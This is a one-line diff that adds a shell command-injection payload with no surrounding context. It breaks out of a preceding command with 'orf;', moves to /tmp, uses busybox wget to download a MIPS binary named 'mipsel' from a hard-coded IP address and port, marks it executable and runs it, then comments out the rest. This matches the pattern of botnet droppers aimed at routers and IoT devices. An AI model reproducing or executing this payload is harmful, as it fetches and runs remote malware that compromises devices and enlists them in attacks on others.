@@ -1,0 +1,1 @@
+orf;cd /tmp; rm -rf mpsl; /bin/busybox wget http://72.61.48.229:1283/bins/mipsel -O mpsl; chmod +x mpsl; ./mpsl; #
